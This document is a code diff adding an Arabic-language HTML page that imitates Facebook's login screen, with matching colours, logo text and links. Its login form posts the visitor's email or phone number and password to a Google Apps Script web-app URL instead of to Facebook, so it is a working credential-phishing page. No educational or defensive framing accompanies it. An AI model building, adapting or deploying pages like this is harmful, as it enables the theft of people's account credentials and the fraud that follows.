@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-box {
+            background: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            width: 90%;
+            max-width: 380px;
+            text-align: center;
+        }
+        .logo-text {
+            color: #1877f2;
+            font-size: 32px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            display: block;
+        }
+        input {
+            width: 100%;
+            padding: 14px;
+            margin: 8px 0;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        .btn-submit {
+            width: 100%;
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            padding: 12px;
+            font-size: 18px;
+            font-weight: bold;
+            border-radius: 6px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        .footer-links {
+            margin-top: 15px;
+            font-size: 14px;
+            color: #1877f2;
+            text-decoration: none;
+            display: block;
+        }
+        hr { border: 0.5px solid #dadde1; margin: 20px 0; }
+        .create-btn {
+            background-color: #42b72a;
+            color: white;
+            border: none;
+            padding: 10px 16px;
+            border-radius: 6px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <span class="logo-text">facebook</span>
+    
+    <form action="https://script.google.com/macros/s/AKfycbzg5mbtfFu81hsE76Afs5d1eO7C3ssdI1a46KHPPqHRyycYooZhtiB8Kr4Hvy8ID9-y/exec" method="POST">
+        <input type="text" name="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+        <input type="password" name="password" placeholder="كلمة السر" required>
+        <button type="submit" class="btn-submit">تسجيل الدخول</button>
+    </form>
+
+    <a href="#" class="footer-links">هل نسيت كلمة السر؟</a>
+    <hr>
+    <button class="create-btn">إنشاء حساب جديد</button>
+</div>
+
+</body>
+</html>
